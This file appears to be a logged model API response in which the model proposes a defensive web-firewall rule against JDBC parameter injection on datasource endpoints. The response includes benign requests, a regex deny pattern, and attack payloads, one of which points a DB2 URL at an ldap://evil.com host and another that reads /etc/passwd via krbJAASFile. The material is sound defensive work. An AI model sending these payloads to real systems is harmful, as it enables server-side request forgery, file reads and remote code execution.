@@ -1,0 +1,140 @@
+{
+ "request_sha256": "42a8b9d6444ad5ba88e2af24e35920fa9d637b9baffeaf5d451d444d1e6f2d33",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource/validate",
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/test\"}",
+           "content_type": "application/json"
+          },
+          {
+           "body": "{\"name\":\"test\",\"type\":\"impala\",\"extraParams\":\"AuthMech=1\"}",
+           "method": "POST",
+           "content_type": "application/json",
+           "target": "/api/datasource/add"
+          },
+          {
+           "target": "/datasource/update",
+           "method": "PUT",
+           "body": "{\"name\":\"mysql\",\"jdbcUrl\":\"jdbc:mysql://localhost:3306/test?useSSL=false\"}",
+           "content_type": "application/json"
+          }
+         ],
+         "spec": {
+          "input_locations": [
+           "json_body",
+           "query",
+           "form_body"
+          ],
+          "methods": [
+           "GET",
+           "POST",
+           "PUT",
+           "DELETE",
+           "OPTIONS"
+          ],
+          "surface_scope": "several_routes",
+          "capability": "Trigger Server-Side Request Forgery (SSRF) and remote code execution via malicious JDBC connection parameters in DB2, Impala, and other datasources.",
+          "attacker_inputs": "Datasource jdbcUrl and extraParams parameters containing ldap://, rmi, krbJAASFile, autoDeserialize, jndi, queryInterceptors, etc. sent via JSON body or query parameters to datasource endpoints.",
+          "invariant": "Datasource configuration parameters must not contain dangerous JNDI, LDAP, deserialization, or interceptor injection parameters.",
+          "legitimate_traffic": "Legitimate datasource configuration and connection testing with standard JDBC URLs and safe parameters.",
+          "vuln_class": "ssrf"
+         },
+         "attack_examples": [
+          {
+           "body": "{\"name\":\"test\",\"type\":\"db2\",\"jdbcUrl\":\"jdbc:db2://localhost:50000/test:ldap://evil.com/a;\"}",
+           "target": "/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST"
+          },
+          {
+           "method": "POST",
+           "body": "{\"name\":\"test\",\"type\":\"impala\",\"extraParams\":\"krbJAASFile=/etc/passwd\"}",
+           "target": "/api/datasource/add",
+           "content_type": "application/json"
+          },
+          {
+           "content_type": "application/json",
+           "target": "/datasource/update",
+           "method": "PUT",
+           "body": "{\"jdbcUrl\":\"jdbc:db2://localhost:50000/test?autoDeserialize=true\"}"
+          },
+          {
+           "body": "{\"jdbcUrl\":\"jdbc:impala://localhost:21050/default?queryInterceptors=evil\"}",
+           "method": "POST",
+           "target": "/datasource/test",
+           "content_type": "application/json"
+          }
+         ],
+         "rules": [
+          {
+           "rationale": "Block JDBC connection strings and extra parameters containing dangerous JNDI, LDAP, deserialization, or authentication injection parameters (such as ldap://, rmi, krbJAASFile, autoDeserialize, jndi, queryInterceptors, etc.) on datasource endpoints to prevent SSRF and RCE.",
+           "methods": [
+            "GET",
+            "POST",
+            "PUT",
+            "DELETE",
+            "OPTIONS"
+           ],
+           "path_match": "route",
+           "path": "/datasource",
+           "conditions": [
+            {
+             "value": "(?:ldap://|ldaps://|rmi|java\\.naming\\.factory\\.initial|java\\.naming\\.provider\\.url|java\\.naming\\.factory\\.object|java\\.naming\\.factory\\.state|autodeserialize|connectionproperties|initsql|krbjaasfile|krb5\\.conf|jndi|queryinterceptors|statementinterceptors|detectcustomcollations)",
+             "operator": "rx",
+             "target": "ARGS",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ]
+        },
+        "id": "call_18275374260540814627"
+       },
+       "thoughtSignature": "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"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 10337,
+   "candidatesTokenCount": 837,
+   "totalTokenCount": 12147,
+   "cachedContentTokenCount": 6109,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 10337
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 6109
+    }
+   ],
+   "thoughtsTokenCount": 973,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "Q1QUa-jLHITNvdIPgu2L0QY"
+ }
+}
